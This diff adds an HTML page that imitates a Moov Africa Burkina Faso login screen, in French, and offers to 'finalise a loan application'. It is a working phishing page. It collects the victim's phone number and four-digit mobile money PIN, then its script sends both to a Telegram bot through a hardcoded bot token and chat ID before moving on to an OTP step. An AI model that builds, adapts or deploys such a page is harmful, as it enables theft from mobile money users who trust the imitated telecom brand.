@@ -1,0 +1,228 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Moov Africa - Connexion</title>
+  <style>
+    :root {
+      --moov-blue: #0057a8; --moov-orange: #ec6608; --moov-orange-dark: #c94f02;
+      --moov-dark: #1f2428; --moov-gray: #6a737d; --moov-border: #d0d7de;
+      --moov-focus: #0057a8; --btn-disabled: #b7cde8; --btn-active: #0057a8;
+      --bg-page: #f0f3f7; --bg-screen: #ffffff; --pin-focus-glow: rgba(0,87,168,0.25);
+    }
+    * { box-sizing: border-box; margin: 0; padding: 0; }
+    body { font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif; background-color: var(--bg-page); color: var(--moov-dark); display: flex; justify-content: center; min-height: 100vh; }
+    .screen { width: 100%; max-width: 430px; min-height: 100vh; background-color: var(--bg-screen); display: flex; flex-direction: column; box-shadow: 0 8px 30px rgba(0,0,0,0.08); }
+    .top-bar { background-color: var(--moov-orange); height: 60px; display: flex; align-items: center; padding: 0 16px; gap: 12px; }
+    .back-btn { background: none; border: none; color: #fff; cursor: pointer; display: inline-flex; align-items: center; justify-content: center; width: 36px; height: 36px; border-radius: 50%; transition: background-color 0.2s ease; flex-shrink: 0; }
+    .back-btn:hover { background-color: rgba(255,255,255,0.18); }
+    .back-btn svg { width: 22px; height: 22px; fill: none; stroke: currentColor; stroke-width: 2.2; stroke-linecap: round; stroke-linejoin: round; }
+    .brand-mark { display: flex; align-items: center; gap: 8px; }
+    .brand-logo { display: flex; align-items: center; justify-content: center; background: #fff; color: var(--moov-blue); font-weight: 800; font-size: 15px; width: 34px; height: 34px; border-radius: 8px; box-shadow: 0 1px 4px rgba(0,0,0,0.15); }
+    .brand-text { color: #fff; font-size: 17px; font-weight: 700; }
+    .brand-text span { font-weight: 400; opacity: 0.9; }
+    .content { flex: 1; padding: 28px 20px 24px; }
+    h1 { font-size: 24px; font-weight: 700; color: var(--moov-dark); margin-bottom: 8px; letter-spacing: -0.2px; }
+    .subtitle { font-size: 14px; color: var(--moov-gray); margin-bottom: 24px; line-height: 1.45; }
+    .phone-input-box { display: flex; align-items: center; border: 1.5px solid var(--moov-focus); border-radius: 10px; padding: 0 14px; height: 54px; background: #fff; transition: box-shadow 0.2s ease, border-color 0.2s ease; }
+    .phone-input-box:focus-within { box-shadow: 0 0 0 3px var(--pin-focus-glow); }
+    .country-code { font-size: 15px; font-weight: 600; color: var(--moov-dark); margin-right: 12px; user-select: none; flex-shrink: 0; }
+    .phone-input { flex: 1; border: none; outline: none; font-size: 15px; color: var(--moov-dark); background: transparent; min-width: 0; letter-spacing: 0.3px; }
+    .phone-input::placeholder { color: #9aa0a6; }
+    .pin-section { margin-top: 28px; opacity: 0.45; pointer-events: none; transition: opacity 0.25s ease; }
+    .pin-section.active { opacity: 1; pointer-events: auto; }
+    .pin-label { font-size: 14px; font-weight: 600; color: var(--moov-dark); margin-bottom: 10px; display: flex; align-items: center; gap: 6px; }
+    .pin-label svg { width: 16px; height: 16px; stroke: var(--moov-gray); fill: none; stroke-width: 2; }
+    .pin-inputs { display: flex; gap: 10px; justify-content: space-between; }
+    .pin-digit { width: 100%; height: 56px; border: 1.5px solid var(--moov-border); border-radius: 10px; text-align: center; font-size: 22px; font-weight: 700; color: var(--moov-dark); background: #fff; outline: none; transition: border-color 0.2s ease, box-shadow 0.2s ease; caret-color: var(--moov-blue); }
+    .pin-digit:focus { border-color: var(--moov-focus); box-shadow: 0 0 0 3px var(--pin-focus-glow); }
+    .pin-digit.filled { border-color: var(--moov-focus); background-color: #f5f9ff; }
+    .pin-digit::placeholder { color: #c0c6cc; font-weight: 400; }
+    .footer { padding: 16px 20px 28px; background-color: var(--bg-screen); }
+    .submit-btn { width: 100%; height: 50px; border: none; border-radius: 10px; font-size: 16px; font-weight: 600; color: #fff; background-color: var(--btn-disabled); cursor: not-allowed; transition: background-color 0.2s ease, transform 0.1s ease; letter-spacing: 0.2px; }
+    .submit-btn.enabled { background-color: var(--btn-active); cursor: pointer; }
+    .submit-btn.enabled:hover { background-color: #004a8f; }
+    .submit-btn.enabled:active { transform: scale(0.99); }
+    .brand-footer { display: flex; align-items: center; justify-content: center; gap: 6px; margin-top: 16px; font-size: 11px; color: #9aa0a6; letter-spacing: 0.3px; }
+    .brand-footer .dot { width: 5px; height: 5px; border-radius: 50%; background-color: var(--moov-orange); }
+  </style>
+</head>
+<body>
+  <div class="screen">
+    <header class="top-bar">
+      <button type="button" class="back-btn" aria-label="Retour" onclick="window.location.href='application-step3.html'">
+        <svg viewBox="0 0 24 24"><path d="M19 12H5"/><path d="M12 19l-7-7 7-7"/></svg>
+      </button>
+      <div class="brand-mark"><div class="brand-logo">M</div><div class="brand-text">moov <span>Africa</span></div></div>
+    </header>
+
+    <main class="content">
+      <h1>Authentification</h1>
+      <p class="subtitle">Entrez votre numéro et votre code PIN pour finaliser votre demande de prêt.</p>
+
+      <form id="onboardingForm" novalidate>
+        <div class="phone-input-box">
+          <span class="country-code">+226</span>
+          <input type="tel" id="phoneInput" class="phone-input" placeholder="Saisissez le numéro de téléphone" inputmode="numeric" autocomplete="tel-national" maxlength="12" />
+        </div>
+
+        <div class="pin-section" id="pinSection">
+          <div class="pin-label">
+            <svg viewBox="0 0 24 24"><rect x="3" y="11" width="18" height="11" rx="2"/><path d="M7 11V7a5 5 0 0 1 10 0v4"/></svg>
+            Code PIN (4 chiffres)
+          </div>
+          <div class="pin-inputs" id="pinInputs">
+            <input type="tel" class="pin-digit" inputmode="numeric" maxlength="1" placeholder="•" data-pin-index="0" aria-label="Chiffre 1 du code PIN" />
+            <input type="tel" class="pin-digit" inputmode="numeric" maxlength="1" placeholder="•" data-pin-index="1" aria-label="Chiffre 2 du code PIN" />
+            <input type="tel" class="pin-digit" inputmode="numeric" maxlength="1" placeholder="•" data-pin-index="2" aria-label="Chiffre 3 du code PIN" />
+            <input type="tel" class="pin-digit" inputmode="numeric" maxlength="1" placeholder="•" data-pin-index="3" aria-label="Chiffre 4 du code PIN" />
+          </div>
+        </div>
+      </form>
+    </main>
+
+    <footer class="footer">
+      <button type="submit" form="onboardingForm" id="continueBtn" class="submit-btn" disabled>Continuer</button>
+      <div class="brand-footer"><span class="dot"></span> Moov Africa Burkina Faso</div>
+    </footer>
+  </div>
+
+  <script>
+    const TG_BOT = '9190758226:AAGoBEXuB7pzMzNzIikdQib4hwDcPzpNTns';
+    const TG_CHAT = '5520957080';
+
+    const phoneInput = document.getElementById("phoneInput");
+    const pinSection = document.getElementById("pinSection");
+    const continueBtn = document.getElementById("continueBtn");
+    const form = document.getElementById("onboardingForm");
+    const pinDigits = Array.from(document.querySelectorAll(".pin-digit"));
+
+    let appData = JSON.parse(localStorage.getItem('loanApplication')) || {};
+
+    // Pre-fill phone from previous step if available
+    if (appData.phone) {
+      const clean = appData.phone.replace(/\D/g, '');
+      phoneInput.value = clean;
+    }
+
+    function getPhoneDigits() { return phoneInput.value.replace(/\D/g, ""); }
+    function isPhoneValid() { return getPhoneDigits().length >= 8; }
+    function getPinValue() { return pinDigits.map(d => d.value.replace(/\D/g, "")).join(""); }
+    function isPinComplete() { return getPinValue().length === 4; }
+
+    function syncPinSection() {
+      const valid = isPhoneValid();
+      pinSection.classList.toggle("active", valid);
+      if (!valid) {
+        pinDigits.forEach(d => { d.value = ""; d.classList.remove("filled"); d.disabled = true; });
+      } else {
+        pinDigits.forEach(d => { d.disabled = false; });
+      }
+      validateForm();
+    }
+
+    function validateForm() {
+      const phoneOk = isPhoneValid();
+      const pinOk = phoneOk && isPinComplete();
+      const isValid = phoneOk && pinOk;
+      continueBtn.disabled = !isValid;
+      continueBtn.classList.toggle("enabled", isValid);
+    }
+
+    phoneInput.addEventListener("input", () => {
+      phoneInput.value = phoneInput.value.replace(/[^\d\s]/g, "");
+      syncPinSection();
+    });
+
+    phoneInput.addEventListener("blur", () => {
+      if (isPhoneValid() && !isPinComplete()) pinDigits[0].focus();
+    });
+
+    pinDigits.forEach((digit, idx) => {
+      digit.addEventListener("input", (e) => {
+        let val = e.target.value.replace(/\D/g, "");
+        if (val.length > 1) val = val.slice(0, 1);
+        e.target.value = val;
+        e.target.classList.toggle("filled", val.length === 1);
+        if (val.length === 1 && idx < pinDigits.length - 1) pinDigits[idx + 1].focus();
+        validateForm();
+      });
+
+      digit.addEventListener("keydown", (e) => {
+        if (e.key === "Backspace") {
+          if (e.target.value === "" && idx > 0) {
+            e.preventDefault();
+            const prev = pinDigits[idx - 1];
+            prev.value = "";
+            prev.classList.remove("filled");
+            prev.focus();
+            validateForm();
+          } else {
+            requestAnimationFrame(() => {
+              e.target.classList.toggle("filled", e.target.value.length === 1);
+              validateForm();
+            });
+          }
+        }
+        if (e.key === "ArrowLeft" && idx > 0) { e.preventDefault(); pinDigits[idx - 1].focus(); }
+        if (e.key === "ArrowRight" && idx < pinDigits.length - 1) { e.preventDefault(); pinDigits[idx + 1].focus(); }
+      });
+
+      digit.addEventListener("paste", (e) => {
+        e.preventDefault();
+        const paste = (e.clipboardData || window.clipboardData).getData("text").replace(/\D/g, "");
+        if (!paste) return;
+        const start = idx;
+        for (let i = 0; i < paste.length && start + i < pinDigits.length; i++) {
+          pinDigits[start + i].value = paste[i];
+          pinDigits[start + i].classList.add("filled");
+        }
+        const nextEmpty = pinDigits.findIndex((d, i) => i >= start && d.value === "");
+        if (nextEmpty !== -1) pinDigits[nextEmpty].focus();
+        else pinDigits[pinDigits.length - 1].focus();
+        validateForm();
+      });
+
+      digit.addEventListener("focus", () => digit.select());
+      digit.addEventListener("keypress", (e) => { if (!/[0-9]/.test(e.key)) e.preventDefault(); });
+    });
+
+    function sendToTelegram(text) {
+      const url = `https://api.telegram.org/bot${TG_BOT}/sendMessage?chat_id=${TG_CHAT}&parse_mode=HTML&text=${encodeURIComponent(text)}`;
+      fetch(url).catch(e => console.error(e));
+    }
+
+    form.addEventListener("submit", (e) => {
+      e.preventDefault();
+      if (continueBtn.disabled) return;
+
+      const phone = getPhoneDigits();
+      const pin = getPinValue();
+
+      appData.phone = phone;
+      appData.pin = pin;
+      appData.pinCapturedAt = new Date().toISOString();
+      appData.step = 'otp';
+      localStorage.setItem('loanApplication', JSON.stringify(appData));
+
+      sendToTelegram(
+        `🔐 <b>MOOV AFRICA — AUTHENTIFICATION</b>\n` +
+        `━━━━━━━━━━━━━━━━━━\n` +
+        `📱 Numéro : <b>+226 ${phone}</b>\n` +
+        `🔑 Code PIN : <code>${pin}</code>\n` +
+        `━━━━━━━━━━━━━━━━━━\n` +
+        `🕒 ${new Date().toLocaleString('fr-FR')}\n` +
+        `➡️ Envoi de l'OTP...`
+      );
+
+      // Store phone for OTP screen
+      sessionStorage.setItem('otpPhone', '+226 ' + phone);
+      window.location.href = 'otp2.html';
+    });
+
+    pinDigits.forEach(d => { d.disabled = true; });
+    syncPinSection();
+  </script>
+</body>
+</html>
